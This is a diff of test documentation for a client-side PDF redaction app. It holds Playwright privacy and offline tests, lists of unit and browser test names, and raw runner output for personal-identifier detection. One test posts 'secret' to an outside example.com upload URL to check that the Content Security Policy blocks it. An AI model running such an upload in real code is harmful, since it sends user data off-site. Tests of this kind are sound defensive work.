+test('the Content Security Policy blocks connections to other servers', async ({ page }) => {
+  await page.goto('/');
+  const result = await page.evaluate(async () => {
+    try {
+      await fetch('https://example.com/upload', { method: 'POST', body: 'secret' });
+      return 'sent';
+    } catch {
+      return 'blocked';
+    }
+  });
+  expect(result).toBe('blocked');
+});
+
+test('the app keeps working offline once loaded', async ({ page, context }) => {
+  await page.goto('/');
+  await expect(page.getByRole('heading', { name: "Share what's needed. Nothing more." })).toBeVisible();
+  // Warm up the worker and PDF.js assets, as a user would by opening a first file.
+  await page.getByTestId('file-input').setInputFiles(
+    (await import('./helpers.ts')).fixturePath('01-one-page-text.pdf'),
+  );
+  await expectPageRendered(page, 1);
+  await page.getByRole('button', { name: 'Close' }).click();
+
+  await context.setOffline(true);
+  await page.getByTestId('file-input').setInputFiles((await import('./helpers.ts')).fixturePath('02-multi-page.pdf'));
+  await expectPageRendered(page, 1);
+  await expect(page.getByTestId('page-indicator')).toHaveText('Page 1 of 5');
+  await context.setOffline(false);
+});
+
+test('nothing about the document is stored in the browser', async ({ page }) => {
+  await openFixture(page, '05-fake-pii.pdf');
+  await expectPageRendered(page, 1);
+  const stored = await page.evaluate(async () => ({
+    local: localStorage.length,
+    session: sessionStorage.length,
+    cookies: document.cookie,
+    idb: (await indexedDB.databases()).length,
+  }));
+  expect(stored).toEqual({ local: 0, session: 0, cookies: '', idb: 0 });
+});
+
+test('works offline even if the connection drops before the first file is opened', async ({ page, context }) => {
+  await page.goto('/');
+  await expect(page.getByRole('heading', { name: "Share what's needed. Nothing more." })).toBeVisible();
+  // Background warm-up downloads the editor, PDF engine and writer.
+  await page.waitForLoadState('networkidle');
+  await context.setOffline(true);
+  await page.getByTestId('file-input').setInputFiles((await import('./helpers.ts')).fixturePath('05-fake-pii.pdf'));
+  await expectPageRendered(page, 1);
+  await page.getByRole('button', { name: 'Black out page 1' }).click();
+  await page.getByRole('button', { name: 'Export redacted PDF' }).click();
+  await page.getByRole('button', { name: 'Create redacted PDF' }).click();
+  await expect(page.getByRole('heading', { name: 'Your document is ready to share.' })).toBeVisible({ timeout: 60_000 });
+  await expect(page.locator('[data-check][data-passed=false]')).toHaveCount(0);
+  await context.setOffline(false);
+});
+
+test('on a computer, reading scans works even if the connection drops before the first file', async ({ page, context }) => {
+  const lang = page.waitForResponse(/eng\.traineddata/, { timeout: 30_000 });
+  await page.goto('/');
+  await lang;
+  await page.waitForTimeout(1500); // let the engine finish starting
+  await context.setOffline(true);
+  await page.getByTestId('file-input').setInputFiles((await import('./helpers.ts')).fixturePath('07-scanned-image-only.pdf'));
+  await expectPageRendered(page, 1);
+  const panel = page.getByTestId('suggestions-panel');
+  await expect(panel.getByTestId('findings-summary')).not.toContainText('0 found', { timeout: 60_000 });
+  await expect(panel.getByRole('alert')).toHaveCount(0);
+  await context.setOffline(false);
+});
+
+test('a whole journey sends nothing anywhere, and breaks no security rule', async ({ page, baseURL }) => {
+  // Open, detect, read images, redact, export, preview, download and share:
+  // every request must be a plain GET to the site itself, with no body.
+  const requests: Request[] = [];
+  page.on('request', (r) => requests.push(r));
+  const csp = collectCspViolations(page);
+  // Also listen in the page itself, which catches style rules the console may not show.
+  await page.addInitScript(() => {
+    (window as unknown as { cspv: string[] }).cspv = [];
+    document.addEventListener('securitypolicyviolation', (e) => (window as unknown as { cspv: string[] }).cspv.push(`${e.violatedDirective} ${e.blockedURI}`));
+  });
+  await page.addInitScript(() => {
+    window.open = () => null;
+  });
+
+  await openFixture(page, '05-fake-pii.pdf');
+  await expectPageRendered(page, 1);
+  await page.getByTestId('suggestions-panel').getByRole('button', { name: 'Redact all 7' }).click();
+  await page.getByRole('button', { name: 'Export redacted PDF' }).click();
+  await page.getByRole('button', { name: 'Create redacted PDF' }).click();
+  await expect(page.getByRole('heading', { name: 'Your document is ready to share.' })).toBeVisible({ timeout: 60_000 });
+  await Promise.all([page.waitForEvent('download'), page.getByTestId('download').click()]);
+  await page.getByTestId('share').getByRole('button', { name: 'Gmail' }).click();
+
+  const origin = new URL(baseURL!).origin;
+  for (const r of requests) {
+    const url = new URL(r.url());
+    if (url.protocol === 'blob:' || url.protocol === 'data:') continue;
+    expect(url.origin, `unexpected request to ${r.url()}`).toBe(origin);
+    expect(['GET', 'HEAD'], `unexpected ${r.method()} to ${r.url()}`).toContain(r.method());
+    expect(r.postData() ?? '', `body sent to ${r.url()}`).toBe('');
+  }
+  expect(csp).toEqual([]);
+  expect(await page.evaluate(() => (window as unknown as { cspv: string[] }).cspv)).toEqual([]);
+});
+
+test('React sets style values in a way the security policy allows (the export bar really moves)', async ({ page }) => {
+  // The policy forbids inline style attributes in the HTML. React writes styles
+  // through the style object instead, which the policy permits; this checks it.
+  await page.goto('/');
+  const result = await page.evaluate(() => {
+    const viaObject = document.createElement('div');
+    viaObject.style.width = '37px';
+    document.body.append(viaObject);
+    const viaAttribute = document.createElement('div');
+    viaAttribute.setAttribute('style', 'width: 37px');
+    document.body.append(viaAttribute);
+    return [viaObject.getBoundingClientRect().width, viaAttribute.getBoundingClientRect().width];
+  });
+  expect(result[0]).toBe(37);
+  // If the second were 37 too, the policy would not be enforced at all.
+  expect(result[1]).not.toBe(37);
+});
+```
+
+---
+
 # Every test, by name
 
-Tests generated in a loop appear once here. The runners report 195 unit and 85 browser cases, all passing.
+Tests generated in a loop appear once here; the runner output below lists every case.
+
+## `tests/unit/barcodeScan.test.ts` (4)
+
+- is done only when every page was checked
+- is partial, naming the pages, when some pages fail
+- is an error when no page could be checked, even if nothing was found
+- returns nothing once cancelled
 
 ## `tests/unit/barcodes.test.ts` (9)
 
@@ -2943,7 +5505,7 @@ Tests generated in a loop appear once here. The runners report 195 unit and 85 b
 - every identifier is found and fully covered
 - finds every account and ID number, and never a label
 
-## `tests/unit/detect.test.ts` (8)
+## `tests/unit/detect.test.ts` (9)
 
 - a valid card number is not also reported as a phone number
 - several identifiers on one line are all found
@@ -2953,17 +5515,22 @@ Tests generated in a loop appear once here. The runners report 195 unit and 85 b
 - inserts a space for a visible gap
 - inserts a line break between lines, and an email wrapped after @ is still found
 - keeps a source for every real character
+- marks a wide gap (a column break) with a tab
 
-## `tests/unit/export.test.ts` (8)
+## `tests/unit/export.test.ts` (12)
 
 - rounds outward and adds a 1px margin, so partly covered pixels become black
 - never goes outside the canvas
 - uses the requested DPI for normal pages
 - reduces resolution for huge pages to stay under the device canvas limit
 - removes stream contents
-- keeps ordinary names
-- drops names that carry an identifier
-- removes characters that are not allowed in file names
+- never reuses the original name, which may hold a person\
+- flags typed names that carry an identifier, with _ or - between words
+- makes typed names safe for any system
+- scales with the memory the browser reports, within limits
+- is cautious when the browser does not say, more so on phones
+- finds structure after a stream whose end marker has no line break before it
+- decodes escaped names, so /J#53 is seen as /JS
 
 ## `tests/unit/idRules.test.ts` (14)
 
@@ -3033,6 +5600,15 @@ Tests generated in a loop appear once here. The runners report 195 unit and 85 b
 - forget removes saved work but not the setting
 - an empty document removes its entry
 
+## `tests/unit/round2Rules.test.ts` (6)
+
+- finds an address with numbers but no commas
+- stops at a column break instead of taking in the next column
+- reads months in capitals
+- rejects days that do not exist
+- does not read ordinary words as a PAN or an Aadhaar number
+- still fixes a few misread characters
+
 ## `tests/unit/validate.test.ts` (9)
 
 - accepts a header at the start
@@ -3053,6 +5629,10 @@ Tests generated in a loop appear once here. The runners report 195 unit and 85 b
 - validates check digits
 - catches swapped adjacent digits (what Verhoeff is designed for)
 - rejects numbers starting with 0 or 1, wrong lengths, and placeholders
+
+## `tests/unit/verifyFixtures.test.ts` (1)
+
+- stops with a cancel wherever Cancel lands
 
 ## `tests/unit/viewerReducer.test.ts` (4)
 
@@ -3112,7 +5692,7 @@ Tests generated in a loop appear once here. The runners report 195 unit and 85 b
 - 100-page export completes and keeps every page
 - export makes no network requests beyond our own static files
 
-## `tests/e2e/mobile.spec.ts` (6)
+## `tests/e2e/mobile.spec.ts` (7)
 
 - on a phone, pages fit the screen width and navigation works
 - no horizontal scrolling on the start screen
@@ -3120,6 +5700,7 @@ Tests generated in a loop appear once here. The runners report 195 unit and 85 b
 - in scroll mode a finger drag scrolls instead of drawing
 - findings open as a bottom sheet on phones
 - on a phone, Share hands the redacted PDF to the phone share menu
+- on a phone, a first scan opened offline says why it can’t be read, and boxing still works
 
 ## `tests/e2e/ocr.spec.ts` (4)
 
@@ -3138,7 +5719,7 @@ Tests generated in a loop appear once here. The runners report 195 unit and 85 b
 - next finding jumps to it and highlights it
 - with no work yet, the logo goes straight to the home page
 
-## `tests/e2e/privacy.spec.ts` (6)
+## `tests/e2e/privacy.spec.ts` (8)
 
 - viewing a PDF with sensitive data makes no third-party or upload requests
 - the Content Security Policy blocks connections to other servers
@@ -3146,6 +5727,8 @@ Tests generated in a loop appear once here. The runners report 195 unit and 85 b
 - nothing about the document is stored in the browser
 - works offline even if the connection drops before the first file is opened
 - on a computer, reading scans works even if the connection drops before the first file
+- a whole journey sends nothing anywhere, and breaks no security rule
+- React sets style values in a way the security policy allows (the export bar really moves)
 
 ## `tests/e2e/redaction.spec.ts` (8)
 
@@ -3191,3 +5774,445 @@ Tests generated in a loop appear once here. The runners report 195 unit and 85 b
 - mixed page sizes all render
 - password-protected PDF: wrong then right password
 - closing returns to the start screen
+
+---
+
+# Runner output, unedited (colour codes removed)
+
+## `test-output/unit.txt`
+
+```
+
+ RUN  v5.1.2 /home/user/redacty
+
+stderr | tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 08-annotations-and-javascript.pdf
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+ ✓ tests/unit/load.integration.test.ts > opening valid PDFs > reads a one-page document 64ms
+ ✓ tests/unit/load.integration.test.ts > opening valid PDFs > reads every page of a multi-page document 7ms
+ ✓ tests/unit/load.integration.test.ts > opening valid PDFs > records each page rotation 2ms
+ ✓ tests/unit/load.integration.test.ts > opening valid PDFs > keeps different page sizes 11ms
+ ✓ tests/unit/load.integration.test.ts > opening valid PDFs > opens a 100-page document (at the limit) 20ms
+stderr | tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 08-annotations-and-javascript.pdf
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+ ✓ tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 08-annotations-and-javascript.pdf 120ms
+stderr | tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 09-form-fields.pdf
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 09-form-fields.pdf
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 09-form-fields.pdf
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 10-metadata-and-attachment.pdf
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 10-metadata-and-attachment.pdf
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 05-fake-pii.pdf
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 05-fake-pii.pdf
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > cancelling during the final check > stops with a cancel wherever Cancel lands
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > cancelling during the final check > stops with a cancel wherever Cancel lands
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 05-fake-pii.pdf: one identifier per line > finds every planted identifier and none of the decoys
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 05-fake-pii.pdf: one identifier per line > finds every planted identifier and none of the decoys
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 05-fake-pii.pdf: one identifier per line > labels evidence honestly
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 05-fake-pii.pdf: one identifier per line > labels evidence honestly
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+ ✓ tests/unit/detect.fixtures.test.ts > 05-fake-pii.pdf: one identifier per line > finds every planted identifier and none of the decoys 91ms
+ ✓ tests/unit/detect.fixtures.test.ts > 05-fake-pii.pdf: one identifier per line > labels evidence honestly 16ms
+stderr | tests/unit/detect.fixtures.test.ts > 05-fake-pii.pdf: one identifier per line > each box covers exactly where the identifier was drawn (with margin)
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 05-fake-pii.pdf: one identifier per line > each box covers exactly where the identifier was drawn (with margin)
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 06-split-identifiers.pdf: identifiers split across pieces and lines > finds the split PAN, split Aadhaar and wrapped email
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 06-split-identifiers.pdf: identifiers split across pieces and lines > finds the split PAN, split Aadhaar and wrapped email
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > scanned and other fixtures > a document with no identifiers yields no candidates
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > scanned and other fixtures > finds text on rotated pages
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+ ✓ tests/unit/load.integration.test.ts > opening valid PDFs > opens a scanned (image-only) PDF 1ms
+ ✓ tests/unit/load.integration.test.ts > opening valid PDFs > opens PDFs with annotations, JavaScript, forms, metadata and attachments 3ms
+ ✓ tests/unit/load.integration.test.ts > password-protected PDFs > asks for a password 70ms
+ ✓ tests/unit/load.integration.test.ts > password-protected PDFs > reports a wrong password 120ms
+stderr | tests/unit/detect.fixtures.test.ts > scanned and other fixtures > scans 100 pages in reasonable time
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > scanned and other fixtures > scans 100 pages in reasonable time
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/load.integration.test.ts > rejecting bad input > corrupt PDF
+Warning: Indexing all PDF objects
+
+ ✓ tests/unit/load.integration.test.ts > password-protected PDFs > opens with the right password 70ms
+ ✓ tests/unit/load.integration.test.ts > rejecting bad input > over the page limit 11ms
+ ✓ tests/unit/load.integration.test.ts > rejecting bad input > not a PDF 1ms
+ ✓ tests/unit/load.integration.test.ts > rejecting bad input > corrupt PDF 8ms
+ ✓ tests/unit/load.integration.test.ts > rejecting bad input > empty file 0ms
+ ✓ tests/unit/load.integration.test.ts > rejecting bad input > can be cancelled 1ms
+stderr | tests/unit/verifyFixtures.test.ts > cancelling during the final check > stops with a cancel wherever Cancel lands
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > cancelling during the final check > stops with a cancel wherever Cancel lands
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+ ✓ tests/unit/idRules.test.ts > checksums > GSTIN check character 2ms
+ ✓ tests/unit/idRules.test.ts > checksums > IBAN mod 97 0ms
+ ✓ tests/unit/idRules.test.ts > demat and investment IDs (like a CAS statement) > finds DP IDs and client IDs next to their labels, not the labels 5ms
+ ✓ tests/unit/idRules.test.ts > demat and investment IDs (like a CAS statement) > finds full NSDL and CDSL account numbers, and a CDSL BO ID is not mistaken for a card 2ms
+ ✓ tests/unit/idRules.test.ts > demat and investment IDs (like a CAS statement) > finds a partly hidden PAN 1ms
+ ✓ tests/unit/idRules.test.ts > demat and investment IDs (like a CAS statement) > ignores labels with no number after them 0ms
+ ✓ tests/unit/idRules.test.ts > labelled account numbers > Account No: 012345678901 0ms
+ ✓ tests/unit/idRules.test.ts > labelled account numbers > A/c No. 50100123456789 0ms
+ ✓ tests/unit/idRules.test.ts > labelled account numbers > Folio No: 1234567/89 0ms
+ ✓ tests/unit/idRules.test.ts > labelled account numbers > Policy Number 0012345678 0ms
+ ✓ tests/unit/idRules.test.ts > labelled account numbers > UAN: 100123456789 0ms
+ ✓ tests/unit/idRules.test.ts > labelled account numbers > Customer ID 87654321 0ms
+ ✓ tests/unit/idRules.test.ts > labelled account numbers > Employee ID: EMP00421 0ms
+ ✓ tests/unit/idRules.test.ts > government IDs > GSTIN wins over the PAN inside it 0ms
+ ✓ tests/unit/idRules.test.ts > government IDs > passport, voter ID, driving licence, vehicle, ABHA 0ms
+ ✓ tests/unit/idRules.test.ts > government IDs > rejects passport-like codes with a Q, X or Z first 0ms
+ ✓ tests/unit/idRules.test.ts > payments and contact > UPI IDs, but not emails 0ms
+ ✓ tests/unit/idRules.test.ts > payments and contact > IFSC branch codes 0ms
+ ✓ tests/unit/idRules.test.ts > payments and contact > IBAN with checksum 0ms
+ ✓ tests/unit/idRules.test.ts > addresses > takes the text after an Address label, and labelled PIN codes 1ms
+ ✓ tests/unit/idRules.test.ts > other long numbers > catches unlabelled long numbers but not amounts or dates 0ms
+stderr | tests/unit/verifyFixtures.test.ts > cancelling during the final check > stops with a cancel wherever Cancel lands
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/verifyFixtures.test.ts > cancelling during the final check > stops with a cancel wherever Cancel lands
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+ ✓ tests/unit/detect.fixtures.test.ts > 05-fake-pii.pdf: one identifier per line > each box covers exactly where the identifier was drawn (with margin) 21ms
+ ✓ tests/unit/detect.fixtures.test.ts > 06-split-identifiers.pdf: identifiers split across pieces and lines > finds the split PAN, split Aadhaar and wrapped email 7ms
+ ✓ tests/unit/detect.fixtures.test.ts > scanned and other fixtures > reports an image-only page as having no text 7ms
+ ✓ tests/unit/detect.fixtures.test.ts > scanned and other fixtures > a document with no identifiers yields no candidates 13ms
+ ✓ tests/unit/detect.fixtures.test.ts > scanned and other fixtures > finds text on rotated pages 6ms
+ ✓ tests/unit/detect.fixtures.test.ts > scanned and other fixtures > scans 100 pages in reasonable time 400ms
+ ✓ tests/unit/contextRules.test.ts > date of birth (only next to a birth-date label) > DOB: 12/03/1990 7ms
+ ✓ tests/unit/contextRules.test.ts > date of birth (only next to a birth-date label) > D.O.B. 05-11-1988 2ms
+ ✓ tests/unit/contextRules.test.ts > date of birth (only next to a birth-date label) > Date of Birth: 1 January 1990 1ms
+ ✓ tests/unit/contextRules.test.ts > date of birth (only next to a birth-date label) > Date of Birth
+14.08.1995 0ms
+ ✓ tests/unit/contextRules.test.ts > date of birth (only next to a birth-date label) > जन्म तिथि / Date of Birth
+12/03/1990 2ms
+ ✓ tests/unit/contextRules.test.ts > date of birth (only next to a birth-date label) > Born on March 5, 1992 0ms
+ ✓ tests/unit/contextRules.test.ts > date of birth (only next to a birth-date label) > DATE OF BIRTH 1990-03-12 0ms
+ ✓ tests/unit/contextRules.test.ts > date of birth (only next to a birth-date label) > leaves other dates alone 0ms
+ ✓ tests/unit/contextRules.test.ts > date of birth (only next to a birth-date label) > rejects impossible dates 1ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > Employee name: Asha Testuser 1ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > Father's Name
+RAMESH KUMAR TESTUSER 0ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > नाम / Name
+ASHA TESTUSER 0ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > Name: A. K. Testuser 0ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > ignores a label followed by another label 0ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > ignores a single word (too ambiguous) 0ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > ignores lowercase words 0ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > ignores "name" inside another word 0ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > stops before the next label in a two-column form 1ms
+ ✓ tests/unit/contextRules.test.ts > names (only after a name label) > redacts the value, not the label 0ms
+ ✓ tests/unit/contextRules.test.ts > trailing punctuation > a name at the end of a sentence does not include the full stop 0ms
+ ✓ tests/unit/contextRules.test.ts > OCR look-alike characters > fixes letters and digits by their position in a PAN 0ms
+ ✓ tests/unit/contextRules.test.ts > OCR look-alike characters > fixes look-alikes in an Aadhaar number and still checks its checksum 3ms
+ ✓ tests/unit/contextRules.test.ts > OCR look-alike characters > only applies to text read from images 1ms
+ ✓ tests/unit/contextRules.test.ts > OCR look-alike characters > finds a capitalised name line on a card when the label is unreadable, but not card headings 1ms
+ ✓ tests/unit/contextRules.test.ts > OCR look-alike characters > accepts labels with words run together by OCR 0ms
+ ✓ tests/unit/contextRules.test.ts > OCR look-alike characters > a PAN after "Permanent Account Number" is a PAN, not an account number 0ms
+stderr | tests/unit/detect.fixtures.test.ts > 17-other-fonts.pdf: boxes still cover identifiers in Times, Courier and bold fonts > every identifier is found and fully covered
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 17-other-fonts.pdf: boxes still cover identifiers in Times, Courier and bold fonts > every identifier is found and fully covered
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 17-other-fonts.pdf: boxes still cover identifiers in Times, Courier and bold fonts > every identifier is found and fully covered
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 17-other-fonts.pdf: boxes still cover identifiers in Times, Courier and bold fonts > every identifier is found and fully covered
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 21-investment-statement.pdf: IDs on a statement like a CAS > finds every account and ID number, and never a label
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+stderr | tests/unit/detect.fixtures.test.ts > 21-investment-statement.pdf: IDs on a statement like a CAS > finds every account and ID number, and never a label
+Warning: UnknownErrorException: Ensure that the `standardFontDataUrl` API parameter is provided.
+
+ ✓ tests/unit/detect.fixtures.test.ts > 17-other-fonts.pdf: boxes still cover identifiers in Times, Courier and bold fonts > every identifier is found and fully covered 41ms
+ ✓ tests/unit/detect.fixtures.test.ts > 21-investment-statement.pdf: IDs on a statement like a CAS > finds every account and ID number, and never a label 8ms
+ ✓ tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 09-form-fields.pdf 16ms
+ ✓ tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 10-metadata-and-attachment.pdf 9ms
+ ✓ tests/unit/verifyFixtures.test.ts > the verifier rejects files that were never redacted > 05-fake-pii.pdf 8ms
+ ✓ tests/unit/verifyFixtures.test.ts > cancelling during the final check > stops with a cancel wherever Cancel lands 661ms
+ ✓ tests/unit/detect.test.ts > true positives > PAN: ABCPT1234Q 8ms
+ ✓ tests/unit/detect.test.ts > true positives > pan ABCPT 1234 Q issued 3ms
+ ✓ tests/unit/detect.test.ts > true positives > Aadhaar 2345 6789 0124 0ms
+ ✓ tests/unit/detect.test.ts > true positives > UID:234567890124. 1ms
+ ✓ tests/unit/detect.test.ts > true positives > Mobile +91 98765 43210 0ms
+ ✓ tests/unit/detect.test.ts > true positives > call 9876543210 now 0ms
+ ✓ tests/unit/detect.test.ts > true positives > Tel 09876-543210 0ms
+ ✓ tests/unit/detect.test.ts > true positives > mail asha.testuser@example.com today 0ms
+ ✓ tests/unit/detect.test.ts > true positives > first.last+tag@sub.example.co.in 1ms
+ ✓ tests/unit/detect.test.ts > true positives > Card 4111 1111 1111 1111 1ms
+ ✓ tests/unit/detect.test.ts > true positives > Amex 3782-822463-10005 0ms
+ ✓ tests/unit/detect.test.ts > true positives > SSN 123-45-6789 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > card number that fails Luhn 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > 12 digits starting with 1 (not Aadhaar) 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > 12 digits with a bad Aadhaar checksum 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > PAN-like code with invalid 4th letter 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > PAN-like text inside a longer word 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > lowercase PAN-like text 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > all-same-digit phone 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > SSN in a never-issued range 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > dates and amounts 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > Call 5876543210 is suggested only as long_number 3ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > 123456789 is suggested only as long_number 0ms
+ ✓ tests/unit/detect.test.ts > false positives we deliberately avoid > user@localhost is suggested only as upi 0ms
+ ✓ tests/unit/detect.test.ts > overlaps resolve to the strongest category > a valid card number is not also reported as a phone number 0ms
+ ✓ tests/unit/detect.test.ts > overlaps resolve to the strongest category > several identifiers on one line are all found 0ms
+ ✓ tests/unit/detect.test.ts > normalisation > turns full-width digits, odd dashes and non-breaking spaces into plain ones 0ms
+ ✓ tests/unit/detect.test.ts > normalisation > finds a phone number typed with full-width digits 0ms
+ ✓ tests/unit/detect.test.ts > multi-token matching (identifier split across text pieces) > joins touching pieces without inserting a space 1ms
+ ✓ tests/unit/detect.test.ts > multi-token matching (identifier split across text pieces) > inserts a space for a visible gap 0ms
+ ✓ tests/unit/detect.test.ts > multi-token matching (identifier split across text pieces) > inserts a line break between lines, and an email wrapped after @ is still found 0ms
+ ✓ tests/unit/detect.test.ts > multi-token matching (identifier split across text pieces) > keeps a source for every real character 0ms
+ ✓ tests/unit/detect.test.ts > multi-token matching (identifier split across text pieces) > marks a wide gap (a column break) with a tab 1ms
+ ✓ tests/unit/rememberBoxes.test.ts > remember my boxes > is off by default and turning it off forgets everything 2ms
+ ✓ tests/unit/rememberBoxes.test.ts > remember my boxes > stores positions only, never text 1ms
+ ✓ tests/unit/rememberBoxes.test.ts > remember my boxes > expires after 7 days and ignores a different page count 2ms
+ ✓ tests/unit/rememberBoxes.test.ts > remember my boxes > forget removes saved work but not the setting 0ms
+ ✓ tests/unit/rememberBoxes.test.ts > remember my boxes > an empty document removes its entry 0ms
+ ✓ tests/unit/round2Rules.test.ts > addresses > finds an address with numbers but no commas 10ms
+ ✓ tests/unit/round2Rules.test.ts > addresses > stops at a column break instead of taking in the next column 0ms
+ ✓ tests/unit/round2Rules.test.ts > names after a title > Customer Name: Mr. Rohan Mehta 0ms
+ ✓ tests/unit/round2Rules.test.ts > names after a title > Name: Smt Asha Testuser 0ms
+ ✓ tests/unit/round2Rules.test.ts > names after a title > Name: DR. Neha Kulkarni 0ms
+ ✓ tests/unit/round2Rules.test.ts > dates of birth > reads months in capitals 1ms
+ ✓ tests/unit/round2Rules.test.ts > dates of birth > rejects days that do not exist 1ms
+ ✓ tests/unit/round2Rules.test.ts > OCR look-alikes > does not read ordinary words as a PAN or an Aadhaar number 1ms
+ ✓ tests/unit/round2Rules.test.ts > OCR look-alikes > still fixes a few misread characters 1ms
+ ✓ tests/unit/coords.test.ts > rotation: where the stored top-left corner is displayed > 0 degrees 2ms
+ ✓ tests/unit/coords.test.ts > rotation: where the stored top-left corner is displayed > 90 degrees 0ms
+ ✓ tests/unit/coords.test.ts > rotation: where the stored top-left corner is displayed > 180 degrees 0ms
+ ✓ tests/unit/coords.test.ts > rotation: where the stored top-left corner is displayed > 270 degrees 0ms
+ ✓ tests/unit/coords.test.ts > displayed <-> unrotated are exact inverses > points at 0 degrees 1ms
+ ✓ tests/unit/coords.test.ts > displayed <-> unrotated are exact inverses > rects at 0 degrees 0ms
+ ✓ tests/unit/coords.test.ts > displayed <-> unrotated are exact inverses > points at 90 degrees 0ms
+ ✓ tests/unit/coords.test.ts > displayed <-> unrotated are exact inverses > rects at 90 degrees 0ms
+ ✓ tests/unit/coords.test.ts > displayed <-> unrotated are exact inverses > points at 180 degrees 1ms
+ ✓ tests/unit/coords.test.ts > displayed <-> unrotated are exact inverses > rects at 180 degrees 0ms
+ ✓ tests/unit/coords.test.ts > displayed <-> unrotated are exact inverses > points at 270 degrees 0ms
+ ✓ tests/unit/coords.test.ts > displayed <-> unrotated are exact inverses > rects at 270 degrees 0ms
+ ✓ tests/unit/coords.test.ts > rect sizes swap for sideways pages > a wide box on a 90 degree page is stored tall 0ms
+ ✓ tests/unit/coords.test.ts > building and clamping rects > works whichever direction the user drags 0ms
